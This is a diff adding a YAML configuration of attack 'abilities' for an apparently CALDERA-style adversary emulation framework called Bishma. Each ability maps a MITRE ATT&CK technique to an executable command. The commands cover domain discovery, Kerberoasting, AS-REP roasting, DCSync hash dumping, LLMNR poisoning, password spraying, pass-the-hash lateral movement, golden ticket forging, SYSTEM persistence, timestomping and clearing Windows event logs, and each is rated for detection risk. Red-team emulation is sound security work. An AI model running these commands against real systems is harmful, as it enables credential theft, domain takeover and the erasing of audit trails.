@@ -1,0 +1,255 @@
+# Bishma Ability Packs — CALDERA-Style Atomic Techniques
+# Each ability maps a MITRE technique to an executable command
+
+discovery:
+  - id: "disc-001"
+    name: "System Information Discovery"
+    technique_id: "T1082"
+    technique_name: "System Information Discovery"
+    executor: "sh"
+    platform: "linux"
+    command: "uname -a && cat /etc/os-release && hostname -I"
+    detection_risk: "low"
+
+  - id: "disc-002"
+    name: "Domain Trust Discovery"
+    technique_id: "T1482"
+    technique_name: "Domain Trust Discovery"
+    executor: "sh"
+    platform: "linux"
+    command: "ldapsearch -x -H ldap://#{dc_ip} -b '' -s base namingContexts"
+    input_params:
+      dc_ip: "Domain controller IP address"
+    detection_risk: "low"
+
+  - id: "disc-003"
+    name: "Network Service Scanning"
+    technique_id: "T1046"
+    technique_name: "Network Service Scanning"
+    executor: "sh"
+    platform: "linux"
+    command: "nmap -sV -sC -p #{ports} #{target_ip} -oA /tmp/scan_#{target_ip}"
+    input_params:
+      target_ip: "Target IP address"
+      ports: "Port range (e.g., 1-1000 or 88,135,139,389,445,636,3389)"
+    output_params:
+      scan_results: "Nmap output file path"
+    detection_risk: "medium"
+
+  - id: "disc-004"
+    name: "AD User Enumeration via LDAP"
+    technique_id: "T1087.002"
+    technique_name: "Account Discovery - Domain Account"
+    executor: "sh"
+    platform: "linux"
+    command: >-
+      ldapsearch -x -H ldap://#{dc_ip} -D '#{domain}\\#{username}' -w '#{password}'
+      -b '#{base_dn}' '(objectClass=user)' sAMAccountName memberOf servicePrincipalName
+    input_params:
+      dc_ip: "Domain controller IP"
+      domain: "Domain name"
+      username: "Username with domain read access"
+      password: "Password or pass-the-hash"
+      base_dn: "Base DN (e.g., DC=corp,DC=local)"
+    detection_risk: "low"
+
+credential_access:
+  - id: "cred-001"
+    name: "AS-REP Roasting"
+    technique_id: "T1558.004"
+    technique_name: "Steal or Forge Kerberos Tickets - AS-REP Roasting"
+    executor: "sh"
+    platform: "linux"
+    command: >-
+      impacket-GetNPUsers #{domain}/#{username}:#{password}
+      -dc-ip #{dc_ip} -format hashcat -outputfile /tmp/asrep_hashes.txt
+    input_params:
+      domain: "Target domain"
+      username: "Valid domain user"
+      password: "User password"
+      dc_ip: "Domain controller IP"
+    output_params:
+      hash_file: "/tmp/asrep_hashes.txt"
+    detection_risk: "medium"
+
+  - id: "cred-002"
+    name: "Kerberoasting"
+    technique_id: "T1558.003"
+    technique_name: "Steal or Forge Kerberos Tickets - Kerberoasting"
+    executor: "sh"
+    platform: "linux"
+    command: >-
+      impacket-GetUserSPNs #{domain}/#{username}:#{password}
+      -dc-ip #{dc_ip} -request -outputfile /tmp/krb5tgs_hashes.txt
+    input_params:
+      domain: "Target domain"
+      username: "Valid domain user"
+      password: "User password"
+      dc_ip: "Domain controller IP"
+    output_params:
+      hash_file: "/tmp/krb5tgs_hashes.txt"
+    detection_risk: "medium"
+
+  - id: "cred-003"
+    name: "DCSync Attack"
+    technique_id: "T1003.006"
+    technique_name: "OS Credential Dumping - DCSync"
+    executor: "sh"
+    platform: "linux"
+    command: >-
+      impacket-secretsdump #{domain}/#{username}:#{password}@#{dc_ip}
+      -just-dc-ntlm -outputfile /tmp/dcsync_hashes
+    input_params:
+      domain: "Target domain"
+      username: "Account with Replicating Directory Changes rights"
+      password: "Password or NTLM hash"
+      dc_ip: "Domain controller IP"
+    detection_risk: "critical"
+    requires_elevation: true
+
+  - id: "cred-004"
+    name: "LLMNR/NBNS Poisoning"
+    technique_id: "T1557.001"
+    technique_name: "Adversary-in-the-Middle - LLMNR/NBT-NS Poisoning"
+    executor: "sh"
+    platform: "linux"
+    command: "responder -I #{interface} -dwPv"
+    input_params:
+      interface: "Network interface (e.g., eth0)"
+    detection_risk: "high"
+
+  - id: "cred-005"
+    name: "Password Spraying via Kerbrute"
+    technique_id: "T1110.003"
+    technique_name: "Brute Force - Password Spraying"
+    executor: "sh"
+    platform: "linux"
+    command: >-
+      kerbrute passwordspray -d #{domain} --dc #{dc_ip}
+      #{userlist} '#{spray_password}'
+    input_params:
+      domain: "Target domain"
+      dc_ip: "Domain controller IP"
+      userlist: "Path to username list"
+      spray_password: "Password to spray"
+    detection_risk: "medium"
+
+lateral_movement:
+  - id: "lat-001"
+    name: "WMI Execution"
+    technique_id: "T1047"
+    technique_name: "Windows Management Instrumentation"
+    executor: "sh"
+    platform: "linux"
+    command: >-
+      impacket-wmiexec #{domain}/#{username}:#{password}@#{target_ip}
+    input_params:
+      domain: "Domain"
+      username: "Username"
+      password: "Password or NTLM hash"
+      target_ip: "Target host IP"
+    detection_risk: "medium"
+
+  - id: "lat-002"
+    name: "WinRM Shell"
+    technique_id: "T1021.006"
+    technique_name: "Remote Services - Windows Remote Management"
+    executor: "sh"
+    platform: "linux"
+    command: >-
+      evil-winrm -i #{target_ip} -u #{username} -p '#{password}'
+    input_params:
+      target_ip: "Target host IP"
+      username: "Username"
+      password: "Password"
+    detection_risk: "medium"
+
+  - id: "lat-003"
+    name: "Pass-the-Hash via CrackMapExec"
+    technique_id: "T1550.002"
+    technique_name: "Use Alternate Authentication Material - Pass the Hash"
+    executor: "sh"
+    platform: "linux"
+    command: >-
+      crackmapexec smb #{target_ip} -u #{username} -H #{ntlm_hash}
+      -d #{domain} --exec-method smbexec -x 'whoami /all'
+    input_params:
+      target_ip: "Target host IP"
+      username: "Username"
+      ntlm_hash: "NTLM hash"
+      domain: "Domain"
+    detection_risk: "high"
+
+persistence:
+  - id: "pers-001"
+    name: "Golden Ticket"
+    technique_id: "T1558.001"
+    technique_name: "Steal or Forge Kerberos Tickets - Golden Ticket"
+    executor: "sh"
+    platform: "linux"
+    command: >-
+      impacket-ticketer -nthash #{krbtgt_hash} -domain-sid #{domain_sid}
+      -domain #{domain} -spn krbtgt/#{domain} #{target_user}
+    input_params:
+      krbtgt_hash: "KRBTGT NTLM hash"
+      domain_sid: "Domain SID"
+      domain: "Domain FQDN"
+      target_user: "Username to impersonate"
+    cleanup: "klist purge"
+    detection_risk: "high"
+    requires_elevation: true
+
+  - id: "pers-002"
+    name: "Scheduled Task Persistence"
+    technique_id: "T1053.005"
+    technique_name: "Scheduled Task/Job - Scheduled Task"
+    executor: "psh"
+    platform: "windows"
+    command: >-
+      schtasks /create /tn '#{task_name}' /tr '#{payload_path}'
+      /sc daily /st 09:00 /ru SYSTEM
+    input_params:
+      task_name: "Scheduled task name"
+      payload_path: "Path to payload on target"
+    cleanup: "schtasks /delete /tn '#{task_name}' /f"
+    detection_risk: "medium"
+
+  - id: "pers-003"
+    name: "AD CS Certificate Abuse (ESC1)"
+    technique_id: "T1649"
+    technique_name: "Steal or Forge Authentication Certificates"
+    executor: "sh"
+    platform: "linux"
+    command: >-
+      certipy-ad find -u #{username}@#{domain} -p '#{password}'
+      -dc-ip #{dc_ip} -vulnerable -stdout
+    input_params:
+      username: "Valid domain user"
+      domain: "Target domain"
+      password: "Password"
+      dc_ip: "Domain controller IP"
+    detection_risk: "medium"
+
+evasion:
+  - id: "evade-001"
+    name: "Timestomping"
+    technique_id: "T1070.006"
+    technique_name: "Indicator Removal - Timestomp"
+    executor: "sh"
+    platform: "linux"
+    command: "touch -r /etc/passwd #{target_file}"
+    input_params:
+      target_file: "File to timestomp"
+    detection_risk: "low"
+
+  - id: "evade-002"
+    name: "Clear Event Logs"
+    technique_id: "T1070.001"
+    technique_name: "Indicator Removal - Clear Windows Event Logs"
+    executor: "psh"
+    platform: "windows"
+    command: >-
+      wevtutil cl Security; wevtutil cl System;
+      wevtutil cl 'Windows PowerShell'
+    detection_risk: "high"
+    requires_elevation: true
